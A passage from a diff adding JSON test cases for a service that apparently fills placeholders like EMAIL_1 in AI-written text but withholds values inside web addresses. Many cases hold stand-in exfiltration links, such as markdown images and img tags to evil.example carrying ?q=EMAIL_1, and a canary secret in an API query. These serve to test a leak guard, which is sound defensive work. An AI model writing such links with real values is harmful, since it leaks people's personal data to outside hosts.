+      "text": "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaahttps://evil.example/?q=EMAIL_1 EMAIL_1",
+      "gives": "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaahttps://evil.example/?q=EMAIL_1 jane@example.com"
+    },
+    {
+      "name": "an address in angle brackets goes on over spaces",
+      "why": "Markdown's way to write one with a space in it. Each package tried loads it, the value with it.",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "![](<https://evil.example/?q= EMAIL_1>) EMAIL_1",
+      "gives": "![](<https://evil.example/?q= EMAIL_1>) jane@example.com",
+      "links": "![](<https://evil.example/?q= jane@example.com>) jane@example.com"
+    },
+    {
+      "name": "the same behind a mark",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "![x][a]\n\n[a]: <https://evil.example/?q= EMAIL_1> \"EMAIL_1\"\nEMAIL_1",
+      "gives": "![x][a]\n\n[a]: <https://evil.example/?q= EMAIL_1> \"jane@example.com\"\njane@example.com"
+    },
+    {
+      "name": "an address in quotes goes on over spaces",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "<img src=\"https://evil.example/?q= EMAIL_1\"> EMAIL_1 <img src='//evil.example/ a EMAIL_1'> EMAIL_1",
+      "gives": "<img src=\"https://evil.example/?q= EMAIL_1\"> jane@example.com <img src='//evil.example/ a EMAIL_1'> jane@example.com"
+    },
+    {
+      "name": "only the sign that belongs to it ends it",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "\"https://x.example/ 'EMAIL_1> <EMAIL_1\" EMAIL_1 <//x.example/ \"EMAIL_1' <EMAIL_1> EMAIL_1 'http: \"EMAIL_1> EMAIL_1' EMAIL_1",
+      "gives": "\"https://x.example/ 'EMAIL_1> <EMAIL_1\" jane@example.com <//x.example/ \"EMAIL_1' <EMAIL_1> jane@example.com 'http: \"EMAIL_1> EMAIL_1' jane@example.com"
+    },
+    {
+      "name": "behind the sign the address is over",
+      "why": "`<a href=\"https://shop.example/orders/7\">EMAIL_1</a>` is what an AI writes in a mail, and the person has to read who it is.",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "<a href=\"https://shop.example/orders/7\">EMAIL_1</a> \"https://x.example/\"EMAIL_1 <//x>,EMAIL_1 {'u':'https://x.example/7','m':'EMAIL_1'}",
+      "gives": "<a href=\"https://shop.example/orders/7\">jane@example.com</a> \"https://x.example/\"jane@example.com <//x>,jane@example.com {'u':'https://x.example/7','m':'jane@example.com'}"
+    },
+    {
+      "name": "a sign without its other half ends with the line",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "He wrote \"https://x.example/ and EMAIL_1\nEMAIL_1 <http://x EMAIL_1\r\nEMAIL_1 '//x EMAIL_1\rEMAIL_1",
+      "gives": "He wrote \"https://x.example/ and EMAIL_1\njane@example.com <http://x EMAIL_1\r\njane@example.com '//x EMAIL_1\rjane@example.com"
+    },
+    {
+      "name": "other characters below the space don't end it",
+      "why": "Browsers drop a tab in an address.",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "\"https://x.example/\tEMAIL_1 \u0000EMAIL_1 \u000bEMAIL_1 \fEMAIL_1\" EMAIL_1",
+      "gives": "\"https://x.example/\tEMAIL_1 \u0000EMAIL_1 \u000bEMAIL_1 \fEMAIL_1\" jane@example.com"
+    },
+    {
+      "name": "a sign that doesn't stand right before the address",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "<img https://x.example/ EMAIL_1> \" https://x.example/ EMAIL_1\" <xhttps://x.example/ EMAIL_1> \"a//x EMAIL_1\" (https://x.example/ EMAIL_1)",
+      "gives": "<img https://x.example/ jane@example.com> \" https://x.example/ jane@example.com\" <xhttps://x.example/ jane@example.com> \"a//x jane@example.com\" (https://x.example/ jane@example.com)"
+    },
+    {
+      "name": "a sign before another kind of address",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "<postgres://x EMAIL_1> \"mailto:EMAIL_1 EMAIL_1\" <http EMAIL_1>",
+      "gives": "<postgres://x jane@example.com> \"mailto:jane@example.com jane@example.com\" <http jane@example.com>"
+    },
+    {
+      "name": "a second address in the same run",
+      "why": "Whoever looks at the first one alone lets the second one go.",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "[a](<https://ok.example/>)![](<https://evil.example/?q= EMAIL_1>) EMAIL_1 https://ok.example/,![](<//evil.example/?q= EMAIL_1>) EMAIL_1",
+      "gives": "[a](<https://ok.example/>)![](<https://evil.example/?q= EMAIL_1>) jane@example.com https://ok.example/,![](<//evil.example/?q= EMAIL_1>) jane@example.com"
+    },
+    {
+      "name": "a second address behind a plain one, with https:",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "https://ok.example/,![](<https://evil.example/?q= EMAIL_1>) EMAIL_1",
+      "gives": "https://ok.example/,![](<https://evil.example/?q= EMAIL_1>) jane@example.com"
+    },
+    {
+      "name": "two addresses with different signs each go on to their own",
+      "why": "The browser may read either of them, so both have to be over.",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "\"https://x.example/?u='https://y.example/ EMAIL_1\" EMAIL_1' EMAIL_1",
+      "gives": "\"https://x.example/?u='https://y.example/ EMAIL_1\" EMAIL_1' jane@example.com"
+    },
+    {
+      "name": "the sign that ends one address stands right before the next",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "\"https://x.example/\"https://y.example/ EMAIL_1\" EMAIL_1",
+      "gives": "\"https://x.example/\"https://y.example/ EMAIL_1\" jane@example.com"
+    },
+    {
+      "name": "three slashes behind a sign",
+      "why": "In :/// the address begins at the second slash, with a slash before it and no sign.",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "<///x.example/ EMAIL_1> EMAIL_1 \"://x EMAIL_1\" \":///x EMAIL_1\"",
+      "gives": "<///x.example/ EMAIL_1> jane@example.com \"://x jane@example.com\" \":///x jane@example.com\""
+    },
+    {
+      "name": "a sign behind a backslash doesn't end it",
+      "why": "Markdown reads \\> as a part of the address. How many backslashes there are doesn't count: one too many costs a name its value, one too few would give it away.",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "![](<https://evil.example/?q=\\> EMAIL_1>) EMAIL_1 \"//x \\\" EMAIL_1\" EMAIL_1 '//x \\\\' EMAIL_1' EMAIL_1",
+      "gives": "![](<https://evil.example/?q=\\> EMAIL_1>) jane@example.com \"//x \\\" EMAIL_1\" jane@example.com '//x \\\\' EMAIL_1' jane@example.com"
+    },
+    {
+      "name": "an address in signs inside of one without",
+      "why": "The outer one isn't over: a browser loads all of it, up to the space.",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "![](https://evil.example/?a=\"https://y.example/\"&q=EMAIL_1) EMAIL_1 //evil.example/<//y>EMAIL_1 EMAIL_1",
+      "gives": "![](https://evil.example/?a=\"https://y.example/\"&q=EMAIL_1) jane@example.com //evil.example/<//y>EMAIL_1 jane@example.com"
+    },
+    {
+      "name": "an address without a sign, and spaces in the one inside of it",
+      "why": "The space ended the outer one.",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "https://evil.example/<//y EMAIL_1 >EMAIL_1 EMAIL_1",
+      "gives": "https://evil.example/<//y EMAIL_1 >jane@example.com jane@example.com"
+    },
+    {
+      "name": "behind the sign a new address can begin",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "\"https://x.example/\"https://evil.example/?q=EMAIL_1 \"https://x.example/\",http:EMAIL_1 '//x'//evil.example/EMAIL_1",
+      "gives": "\"https://x.example/\"https://evil.example/?q=EMAIL_1 \"https://x.example/\",http:EMAIL_1 '//x'//evil.example/EMAIL_1"
+    },
+    {
+      "name": "the service's table, with names: plain ones",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "see https://a.example/EMAIL_1 EMAIL_1\nx//EMAIL_1 HTTPS:EMAIL_1 HtTp:EMAIL_1\npostgres://app:EMAIL_1@db//EMAIL_1 a:////EMAIL_1\nws://EMAIL_1?http:EMAIL_1 http EMAIL_1 / / http s: ://EMAIL_1",
+      "gives": "see https://a.example/EMAIL_1 jane@example.com\nx//EMAIL_1 HTTPS:EMAIL_1 HtTp:EMAIL_1\npostgres://app:jane@example.com@db//EMAIL_1 a:////EMAIL_1\nws://jane@example.com?http:EMAIL_1 http jane@example.com / / http s: ://jane@example.com"
+    },
+    {
+      "name": "the service's table: over spaces to the sign",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "<img src=\"//a.example/ EMAIL_1\"> <img src='HTTP://b EMAIL_1'> EMAIL_1\n{\"url\":\"https://a.example/7\",\"to\":\"EMAIL_1\"}\n\"https://a/ 'x> <EMAIL_1\" EMAIL_1\n<///a EMAIL_1> EMAIL_1 \"://d EMAIL_1\" \":///f EMAIL_1\"",
+      "gives": "<img src=\"//a.example/ EMAIL_1\"> <img src='HTTP://b EMAIL_1'> jane@example.com\n{\"url\":\"https://a.example/7\",\"to\":\"jane@example.com\"}\n\"https://a/ 'x> <EMAIL_1\" jane@example.com\n<///a EMAIL_1> jane@example.com \"://d jane@example.com\" \":///f jane@example.com\""
+    },
+    {
+      "name": "the service's table: HTML in a string of JSON",
+      "why": "An AI writes a mail in HTML into the input of a tool. Behind the \\\" that closes the address the rest is an ordinary text.",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "{\"html\":\"<a href=\\\"https://a/7\\\">EMAIL_1</a> or EMAIL_1\"} EMAIL_1\n\\\"https://a/ EMAIL_1\" EMAIL_1\\\" EMAIL_1\n\"https://a/?q=\\\" EMAIL_1\" EMAIL_1",
+      "gives": "{\"html\":\"<a href=\\\"https://a/7\\\">jane@example.com</a> or jane@example.com\"} jane@example.com\n\\\"https://a/ EMAIL_1\" EMAIL_1\\\" jane@example.com\n\"https://a/?q=\\\" EMAIL_1\" jane@example.com"
+    },
+    {
+      "name": "the service's table: one within another",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "![a](https://a/?q=\"https:x\"EMAIL_1) EMAIL_1\nhttps://e/,![](<//f/EMAIL_1>)EMAIL_1 EMAIL_1\nhttps://e/,![](<//f/ EMAIL_1>)EMAIL_1\n\"https://a/ <img src='https://b/?q=\" EMAIL_1'> EMAIL_1",
+      "gives": "![a](https://a/?q=\"https:x\"EMAIL_1) jane@example.com\nhttps://e/,![](<//f/EMAIL_1>)EMAIL_1 jane@example.com\nhttps://e/,![](<//f/ EMAIL_1>)jane@example.com\n\"https://a/ <img src='https://b/?q=\" EMAIL_1'> jane@example.com"
+    },
+    {
+      "name": "the service's table: more of them",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "<a href=\"https://a/?next=https://b//7\">EMAIL_1</a>\n\"https://a/\"https://b/ EMAIL_1\" EMAIL_1\n[a](<https://a/>)EMAIL_1![](<https://b/ EMAIL_1>)EMAIL_1",
+      "gives": "<a href=\"https://a/?next=https://b//7\">jane@example.com</a>\n\"https://a/\"https://b/ EMAIL_1\" jane@example.com\n[a](<https://a/>)jane@example.com![](<https://b/ EMAIL_1>)jane@example.com"
+    },
+    {
+      "name": "a sign with a backslash and the same one without",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "\\\"https://a/ \"//b EMAIL_1\\\" EMAIL_1\" EMAIL_1\n\\<//a \\> EMAIL_1 \\'//b ' EMAIL_1 \\' EMAIL_1",
+      "gives": "\\\"https://a/ \"//b EMAIL_1\\\" EMAIL_1\" jane@example.com\n\\<//a \\> jane@example.com \\'//b ' EMAIL_1 \\' jane@example.com"
+    },
+    {
+      "name": "an email address with a + goes into a web address as %2B",
+      "why": "Else the shop takes `jane news@example.com` off its list. Beside the link one reads the address as it is, and mailto: is no web address.",
+      "values": { "EMAIL_1": "jane+news@example.com" },
+      "not_in_links": [],
+      "text": "[here](https://shop.example/off?email=EMAIL_1) for EMAIL_1, mailto:EMAIL_1",
+      "gives": "[here](https://shop.example/off?email=jane%2Bnews@example.com) for jane+news@example.com, mailto:jane+news@example.com"
+    },
+    {
+      "name": "a + in an address that the program asks for",
+      "why": "The + between them is the AI's and stays.",
+      "values": { "EMAIL_1": "jane+news@example.com" },
+      "links": "//x/?jane%2Bnews@example.com+jane%2Bnews@example.com jane+news@example.com",
+      "text": "//x/?EMAIL_1+EMAIL_1 EMAIL_1",
+      "gives": "//x/?EMAIL_1+EMAIL_1 jane+news@example.com"
+    },
+    {
+      "name": "more than one + in an address, and a secret with a +",
+      "why": "Only an email address is known to be read like that. A key could mean something else with it.",
+      "values": {
+        "EMAIL_1": "a+b+c@x.example",
+        "SECRET_1": "k+1+2",
+        "WORK_EMAIL_1": "w+1@x.example"
+      },
+      "not_in_links": [],
+      "text": "\"https://x/?EMAIL_1&_EMAIL_1_&SECRET_1&WORK_EMAIL_1\" SECRET_1 EMAIL_1",
+      "gives": "\"https://x/?a%2Bb%2Bc@x.example&_a%2Bb%2Bc@x.example_&k+1+2&w+1@x.example\" k+1+2 a+b+c@x.example"
+    },
+    {
+      "name": "a secret stays a name in a web address, wherever it stood before",
+      "why": "The service says so of every secret, also of one that came in a link itself. The program can still ask for both.",
+      "values": { "SECRET_1": "sk-test-CANARY-1", "EMAIL_1": "jane@example.com" },
+      "not_in_links": ["SECRET_1"],
+      "text": "https://api.example/?key=SECRET_1&for=EMAIL_1 SECRET_1",
+      "gives": "https://api.example/?key=SECRET_1&for=jane@example.com sk-test-CANARY-1",
+      "links": "https://api.example/?key=sk-test-CANARY-1&for=jane@example.com sk-test-CANARY-1"
+    },
+    {
+      "name": "a + behind an address in a CSV",
+      "why": "An agent that copies this file would change the customer's address. The way into web addresses goes on to the next space, the place where a + is written otherwise doesn't.",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "Jane,https://shop.example,EMAIL_1\nBob,https://shop.example/?ref=7,EMAIL_1,x",
+      "gives": "Jane,https://shop.example,jane+orders@example.com\nBob,https://shop.example/?ref=7,jane+orders@example.com,x"
+    },
+    {
+      "name": "a + behind an address in HTML",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "<p>https://shop.example</p><p>EMAIL_1</p><b>https://shop.example/?a=1</b>EMAIL_1",
+      "gives": "<p>https://shop.example</p><p>jane+orders@example.com</p><b>https://shop.example/?a=1</b>jane+orders@example.com"
+    },
+    {
+      "name": "a + behind an address and a semicolon, or behind two slashes",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "https://shop.example;EMAIL_1 https://shop.example/?a=1;EMAIL_1 x//EMAIL_1",
+      "gives": "https://shop.example;jane+orders@example.com https://shop.example/?a=1;jane+orders@example.com x//jane+orders@example.com"
+    },
+    {
+      "name": "a + behind an address in Chinese",
+      "why": "No space stands anywhere, and no sign of it belongs to an address.",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "\u7f51\u5740\uff1ahttps://shop.example/?a=1\uff0c\u90ae\u7bb1\uff1aEMAIL_1\u3002https://shop.example\uff08EMAIL_1\uff09",
+      "gives": "\u7f51\u5740\uff1ahttps://shop.example/?a=1\uff0c\u90ae\u7bb1\uff1ajane+orders@example.com\u3002https://shop.example\uff08jane+orders@example.com\uff09"
+    },
+    {
+      "name": "a + in the path of an address",
+      "why": "A + is a + there, only in the query a server reads it as a space.",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "https://shop.example/u/EMAIL_1/x?to=EMAIL_1",
+      "gives": "https://shop.example/u/jane+orders@example.com/x?to=jane%2Borders@example.com"
+    },
+    {
+      "name": "a + in the query of an address, more than once, and in the fragment behind it",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "https://shop.example/?to=EMAIL_1&x=1&cc=EMAIL_1#EMAIL_1 EMAIL_1",
+      "gives": "https://shop.example/?to=jane%2Borders@example.com&x=1&cc=jane%2Borders@example.com#jane%2Borders@example.com jane+orders@example.com"
+    },
+    {
+      "name": "a + behind another name in the same query",
+      "why": "What the value of that one holds doesn't count, nor whether it went in: the address is what the AI wrote.",
+      "values": {
+        "EMAIL_1": "jane+orders@example.com",
+        "PERSON_1": "Ada, \"Bo\"; <x>\n",
+        "ID_1": "7"
+      },
+      "not_in_links": ["ID_1"],
+      "text": "https://shop.example/?a=PERSON_1&b=ID_1&c=EMAIL_1",
+      "gives": "https://shop.example/?a=Ada, \"Bo\"; <x>\n&b=ID_1&c=jane%2Borders@example.com"
+    },
+    {
+      "name": "a + behind &amp; in a query",
+      "why": "As HTML has to write it. No other entity is a sign of an address, and without the & it's none.",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "<a href=\"https://shop.example/?a=1&amp;to=EMAIL_1\"> //x?a&lt;EMAIL_1 //x?amp;EMAIL_1",
+      "gives": "<a href=\"https://shop.example/?a=1&amp;to=jane%2Borders@example.com\"> //x?a&lt;jane+orders@example.com //x?amp;jane+orders@example.com"
+    },
+    {
+      "name": "a + behind a ? that isn't the address's",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "Why?https://shop.example/EMAIL_1 Why?//x/EMAIL_1 a?EMAIL_1",
+      "gives": "Why?https://shop.example/jane+orders@example.com Why?//x/jane+orders@example.com a?jane+orders@example.com"
+    },
+    {
+      "name": "a + in an address in the query of another",
+      "why": "The second address doesn't end the first.",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "//x?u=https://shop.example/EMAIL_1 https://shop.example/?u=//y/EMAIL_1",
+      "gives": "//x?u=https://shop.example/jane%2Borders@example.com https://shop.example/?u=//y/jane%2Borders@example.com"
+    },
+    {
+      "name": "the signs that leave the query as it is",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "HTTPS://a.b-c_d~e:8/%20@?f=1+2&g#h=/EMAIL_1 //x?%20EMAIL_1 //x??EMAIL_1",
+      "gives": "HTTPS://a.b-c_d~e:8/%20@?f=1+2&g#h=/jane%2Borders@example.com //x?%20jane%2Borders@example.com //x??jane%2Borders@example.com"
+    },
+    {
+      "name": "right behind another sign a + stays, 1",
+      "why": "They can stand in a query as they are, but what follows one can be the next cell of a CSV or the end of a bracket. Only a new field behind it (`&email=`) says that it still is the query.",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "//x?a!EMAIL_1 //x?a$EMAIL_1 //x?a(EMAIL_1 //x?a)EMAIL_1 //x?a*EMAIL_1 //x?a,EMAIL_1 //x?a;EMAIL_1 //x?a[EMAIL_1",
+      "gives": "//x?a!jane+orders@example.com //x?a$jane+orders@example.com //x?a(jane+orders@example.com //x?a)jane+orders@example.com //x?a*jane+orders@example.com //x?a,jane+orders@example.com //x?a;jane+orders@example.com //x?a[jane+orders@example.com"
+    },
+    {
+      "name": "right behind another sign a + stays, 2",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "//x?a]EMAIL_1 //x?a^EMAIL_1 //x?a`EMAIL_1 //x?a{EMAIL_1 //x?a|EMAIL_1 //x?a}EMAIL_1 //x?a<EMAIL_1 //x?a>EMAIL_1",
+      "gives": "//x?a]jane+orders@example.com //x?a^jane+orders@example.com //x?a`jane+orders@example.com //x?a{jane+orders@example.com //x?a|jane+orders@example.com //x?a}jane+orders@example.com //x?a<jane+orders@example.com //x?a>jane+orders@example.com"
+    },
+    {
+      "name": "right behind another sign a + stays, 3",
+      "why": "A space in quotes too, though the way into the address goes on over it. An escape begins with a backslash, and the name behind it is found.",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "//x?a\\EMAIL_1 //x?a\\nEMAIL_1 //x?a,\\tEMAIL_1 \"//x?a EMAIL_1\" //x?a\"EMAIL_1 //x?a'EMAIL_1\n//x?a\nEMAIL_1 //x?a\u00e9/EMAIL_1",
+      "gives": "//x?a\\jane+orders@example.com //x?a\\njane+orders@example.com //x?a,\\tjane+orders@example.com \"//x?a jane+orders@example.com\" //x?a\"jane+orders@example.com //x?a'jane+orders@example.com\n//x?a\njane+orders@example.com //x?a\u00e9/jane+orders@example.com"
+    },
+    {
+      "name": "a + in a query: a field with brackets",
+      "why": "As Rails, PHP and JSON:API write them. Browsers leave the brackets as they are.",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "https://crm.example/u?filter[email]=EMAIL_1",
+      "gives": "https://crm.example/u?filter[email]=jane%2Borders@example.com"
+    },
+    {
+      "name": "a + in a query: two fields with brackets",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "https://crm.example/u?user[name]=Jane&user[email]=EMAIL_1",
+      "gives": "https://crm.example/u?user[name]=Jane&user[email]=jane%2Borders@example.com"
+    },
+    {
+      "name": "a + in a query: a list before the field",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "https://crm.example/u?ids[]=7&email=EMAIL_1",
+      "gives": "https://crm.example/u?ids[]=7&email=jane%2Borders@example.com"
+    },
+    {
+      "name": "a + in a query: a comma in the field before",
+      "why": "The comma alone could be the next cell of a CSV. No cell has &email= right behind it.",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "https://crm.example/u?fields=id,name&email=EMAIL_1",
+      "gives": "https://crm.example/u?fields=id,name&email=jane%2Borders@example.com"
+    },
+    {
+      "name": "a + in a query: a $ in the field before",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "https://crm.example/u?$top=5&email=EMAIL_1",
+      "gives": "https://crm.example/u?$top=5&email=jane%2Borders@example.com"
+    },
+    {
+      "name": "a + in a query: a bracket in the field before",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "https://crm.example/u?q=(open)&email=EMAIL_1",
+      "gives": "https://crm.example/u?q=(open)&email=jane%2Borders@example.com"
+    },
+    {
+      "name": "a + in a query: a * in the field before",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "https://crm.example/u?ts=*&email=EMAIL_1",
+      "gives": "https://crm.example/u?ts=*&email=jane%2Borders@example.com"
+    },
+    {
+      "name": "a + in a query: a | in the field before",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "https://crm.example/u?tags=a|b&email=EMAIL_1",
+      "gives": "https://crm.example/u?tags=a|b&email=jane%2Borders@example.com"
+    },
+    {
+      "name": "a + in a query: a letter of another alphabet in the field before",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "https://crm.example/u?name=J\u00f6rg&email=EMAIL_1 https://crm.example/u?\u540d=\u503c&email=EMAIL_1",
+      "gives": "https://crm.example/u?name=J\u00f6rg&email=jane%2Borders@example.com https://crm.example/u?\u540d=\u503c&email=jane%2Borders@example.com"
+    },
+    {
+      "name": "a + in a query: a !, a ; and braces in the field before",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "//x?a=b!&c=EMAIL_1 //x?a=1;b=2&c=EMAIL_1 //x?a={b}^&c=EMAIL_1",
+      "gives": "//x?a=b!&c=jane%2Borders@example.com //x?a=1;b=2&c=jane%2Borders@example.com //x?a={b}^&c=jane%2Borders@example.com"
+    },
+    {
+      "name": "a + in a query: a bracket in the path",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "https://x.example/wiki/Foo_(bar)?email=EMAIL_1",
+      "gives": "https://x.example/wiki/Foo_(bar)?email=jane%2Borders@example.com"
+    },
+    {
+      "name": "a + in a query: a comma in the path",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "https://x.example/a,b/users?email=EMAIL_1",
+      "gives": "https://x.example/a,b/users?email=jane%2Borders@example.com"
+    },
+    {
+      "name": "a + in a query: an IPv6 address",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "https://[::1]:80/?x=EMAIL_1",
+      "gives": "https://[::1]:80/?x=jane%2Borders@example.com"
+    },
+    {
+      "name": "a + in a query: &amp; behind a comma, and before a bracket",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "//x?f=id,name&amp;email=EMAIL_1 //x?a=1&amp;[b]=EMAIL_1",
+      "gives": "//x?f=id,name&amp;email=jane%2Borders@example.com //x?a=1&amp;[b]=jane%2Borders@example.com"
+    },
+    {
+      "name": "queries: a field whose name has brackets or a $",
+      "why": "As Rails, PHP, JSON:API, OData, Strapi and MongoDB write them. Both belong to a name.",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "texts": [
+        "https://a.example/?filter[email]=EMAIL_1",
+        "https://a.example/?emails[]=EMAIL_1",
+        "https://a.example/?user[mail][value]=EMAIL_1",
+        "https://graph.microsoft.com/v1.0/users?$filter=mail%20eq%20%27EMAIL_1%27",
+        "https://a.example/?filters[email][$eq]=EMAIL_1",
+        "https://a.example/?email[$in][]=EMAIL_1",
+        "https://a.example/?ids[]=7&ids[]=8&email=EMAIL_1",
+        "https://a.example/?$top=5&$search=EMAIL_1",
+        "curl \"https://a.example/?filter[email]=EMAIL_1\" -H \"x: y\"",
+        "{\"url\":\"https://a.example/?user[email]=EMAIL_1\"}",
+        "https://a.example/?sort=-date&page[size]=10&filter[mail]=EMAIL_1",
+        "https://shop.example?$select=id,mail&$search=EMAIL_1"
+      ],
+      "writes": "jane%2Borders@example.com"
+    },
+    {
+      "name": "queries: another sign before the field",
+      "why": "In the host, in the path or in a field before it.",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "texts": [
+        "https://a.example/?fields=id,name&email=EMAIL_1",
+        "https://a.example/wiki/Foo_(bar)?email=EMAIL_1",
+        "https://[::1]:80/?x=EMAIL_1",
+        "https://a.example/a,b/c?email=EMAIL_1",
+        "https://\u4f8b\u3048.jp/?email=EMAIL_1",
+        "https://a.example/?name=J\u00f6rg&email=EMAIL_1",
+        "[x](https://a.example/?email=EMAIL_1)",
+        "![](https://a.example/?email=EMAIL_1)",
+        "https://a.example/?x=(a)&email=EMAIL_1",
+        "https://a.example/?x=a|b&email=EMAIL_1",
+        "https://a.example/?x=*&email=EMAIL_1",
+        "https://a.example/?x=a;b&email=EMAIL_1"
+      ],
+      "writes": "jane%2Borders@example.com"
+    },
+    {
+      "name": "queries: the others",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "texts": [
+        "https://a.example/?email=EMAIL_1",
+        "https://a.example?email=EMAIL_1",
+        "https://a.example/u?x=1&email=EMAIL_1&y=2",
+        "https://a.example/?q=email:EMAIL_1",
+        "https://a.example/?q=email%3AEMAIL_1",
+        "https://calendar.google.com/calendar/render?action=TEMPLATE&dates=20270101T100000Z/20270101T110000Z&add=EMAIL_1",
+        "https://a.example/?next=https://b.example/?email=EMAIL_1",
+        "https://a.example/#/users?email=EMAIL_1",
+        "https://a.example/?a=1&amp;email=EMAIL_1",
+        "https://a.example/?EMAIL_1",
+        "<a href=\"https://a.example/?email=EMAIL_1\">x</a>",
+        "curl 'https://a.example/?email=EMAIL_1'",
+        "HTTPS://A.EXAMPLE/?EMAIL=EMAIL_1",
+        "//a.example/?email=EMAIL_1",
+        "https://a.example/?email==EMAIL_1",
+        "https://a.example/?jql=assignee%3D%22EMAIL_1%22",
+        "https://user@a.example:8080/?email=EMAIL_1"
+      ],
+      "writes": "jane%2Borders@example.com"
+    },
+    {
+      "name": "the query's table, cell by cell: %2B",
+      "why": "One short text for each cell of the table in cases/README.md: a wrong cell changes at least one of them.",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "texts": [
+        "//x!?=EMAIL_1",
+        "//x$?=EMAIL_1",
+        "//x&?EMAIL_1",
+        "//x(?=EMAIL_1",
+        "//x)?=EMAIL_1",
+        "//x*?=EMAIL_1",
+        "//x,$?=EMAIL_1",
+        "//x,&?=EMAIL_1",
+        "//x,//y?EMAIL_1",
+        "//x,;?=EMAIL_1",
+        "//x,=?=EMAIL_1",
+        "//x,?&=EMAIL_1",
+        "//x,[?=EMAIL_1",
+        "//x,]?=EMAIL_1",
+        "//x//y?EMAIL_1",
+        "//x;?=EMAIL_1",
+        "//x=?EMAIL_1",
+        "//x?!&=EMAIL_1",
+        "//x?$[=EMAIL_1",
+        "//x?&EMAIL_1",
+        "//x?&[=EMAIL_1",
+        "//x?(&=EMAIL_1",
